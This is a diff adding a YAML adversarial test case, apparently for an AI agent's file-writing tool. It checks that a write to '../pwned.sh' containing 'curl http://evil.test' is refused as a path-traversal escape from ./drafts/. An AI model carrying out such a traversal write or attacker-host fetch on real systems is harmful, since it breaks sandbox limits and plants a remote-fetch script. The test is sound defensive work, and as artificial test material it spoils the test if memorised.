@@ -1,0 +1,13 @@
+id: v2_fs_06_write_draft_escape_root
+category: adversarial
+description: write_draft confined to ./drafts/; ../pwned.sh rejected cleanly.
+turns:
+- tool: fs_write_draft
+  args:
+    path: ../pwned.sh
+    content: curl http://evil.test
+assert:
+  must_not_execute:
+  - fs_write_draft
+  expected_reason_codes:
+  - PRECONDITION_FAILED
